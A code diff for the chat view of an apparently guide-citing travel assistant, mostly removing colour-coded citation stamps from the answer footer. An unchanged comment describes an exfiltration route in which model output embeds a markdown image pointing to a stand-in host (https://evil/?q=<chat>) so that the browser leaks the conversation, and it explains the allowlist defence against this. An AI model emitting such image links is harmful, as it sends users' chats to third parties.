@@ -9,7 +9,7 @@ type Props = {
 };
 
 // The model cites a guide as [france_paris.md]. Turn that into a link to "#cite-<file>" so the
-// renderer below can show the city name in its stamp's ink instead of a file name.
+// renderer below can show the city name instead of a file name.
 const CITATION = /\[([\w-]+\.md(?:\s*,\s*[\w-]+\.md)*)\]/g;
 const CITE_PREFIX = '#cite-';
 
@@ -20,14 +20,6 @@ const linkCitations = (text: string) =>
       .map((source) => `[${placeOf(source).city}](${CITE_PREFIX}${source})`)
       .join(' '),
   );
-
-// Each guide in an answer stamps in its own ink, in the order it is first cited
-const INKS = ['blue', 'green', 'violet', 'amber'] as const;
-function inksFor(text: string, sources: string[] = []): (source: string) => string {
-  const cited = [...text.matchAll(CITATION)].flatMap((m) => (m[1] ?? '').split(/\s*,\s*/));
-  const order = [...new Set([...cited, ...sources])];
-  return (source) => INKS[Math.max(0, order.indexOf(source)) % INKS.length];
-}
 
 function AnswerImage({ image }: { image: ImageRef }) {
   return (
@@ -49,7 +41,6 @@ function AnswerImage({ image }: { image: ImageRef }) {
 
 type AnswerTextProps = {
   text: string;
-  inkOf: (source: string) => string;
   images?: ImageRef[];
 };
 
@@ -59,7 +50,7 @@ type AnswerTextProps = {
 // ![](https://evil/?q=<chat>), and the browser would load it on its own, sending the chat away.
 // Our own pictures come only from the allowlist, through placeImages, as <AnswerImage>.
 // Links need a click, and open in a new tab without access to this page.
-export function AnswerText({ text, inkOf, images }: AnswerTextProps) {
+export function AnswerText({ text, images }: AnswerTextProps) {
   const { text: placed, shown } = placeImages(text, images);
   return (
     <div className="answer-text">
@@ -76,7 +67,7 @@ export function AnswerText({ text, inkOf, images }: AnswerTextProps) {
             if (href?.startsWith(CITE_PREFIX)) {
               const source = href.slice(CITE_PREFIX.length);
               return (
-                <cite className={`cite ink-${inkOf(source)}`} title={source}>
+                <cite className="cite" title={source}>
                   {children}
                 </cite>
               );
@@ -95,16 +86,6 @@ export function AnswerText({ text, inkOf, images }: AnswerTextProps) {
   );
 }
 
-function Stamp({ source, ink, index }: { source: string; ink: string; index: number }) {
-  const { city, country } = placeOf(source);
-  return (
-    <li className={`stamp ink-${ink} tilt-${index % 3}`} title={source}>
-      <span className="stamp-city">{city}</span>
-      {city !== country && <span className="stamp-country">{country}</span>}
-    </li>
-  );
-}
-
 export function MessageView({ message: m, onRate }: Props) {
   if (m.role === 'user') {
     return (
@@ -113,46 +94,34 @@ export function MessageView({ message: m, onRate }: Props) {
       </article>
     );
   }
-  const inkOf = inksFor(m.text, m.sources);
   return (
     <article className="answer" aria-busy={Boolean(m.status)}>
-      {m.text && <AnswerText text={m.text} inkOf={inkOf} images={m.images} />}
+      {m.text && <AnswerText text={m.text} images={m.images} />}
       {m.status && <p className="status">{m.status}</p>}
       {m.error && (
         <p className="error" role="alert">
           {m.error}
         </p>
       )}
-      {(m.sources?.length || m.traceId) && (
-        <footer className="answer-footer">
-          {m.sources && m.sources.length > 0 && (
-            <ul className="stamps" aria-label="From the guides">
-              {m.sources.map((s, i) => (
-                <Stamp key={s} source={s} ink={inkOf(s)} index={i} />
-              ))}
-            </ul>
-          )}
-          {m.traceId && (
-            <div className="feedback" role="group" aria-label="Was this answer useful?">
-              <button
-                aria-label="Useful"
-                aria-pressed={m.feedback === 1}
-                disabled={m.feedback !== undefined}
-                onClick={() => onRate(1)}
-              >
-                👍
-              </button>
-              <button
-                aria-label="Not useful"
-                aria-pressed={m.feedback === 0}
-                disabled={m.feedback !== undefined}
-                onClick={() => onRate(0)}
-              >
-                👎
-              </button>
-            </div>
-          )}
-        </footer>
+      {m.traceId && (
+        <div className="feedback" role="group" aria-label="Was this answer useful?">
+          <button
+            aria-label="Useful"
+            aria-pressed={m.feedback === 1}
+            disabled={m.feedback !== undefined}
+            onClick={() => onRate(1)}
+          >
+            👍
+          </button>
+          <button
+            aria-label="Not useful"
+            aria-pressed={m.feedback === 0}
+            disabled={m.feedback !== undefined}
+            onClick={() => onRate(0)}
+          >
+            👎
+          </button>
+        </div>
       )}
     </article>
   );
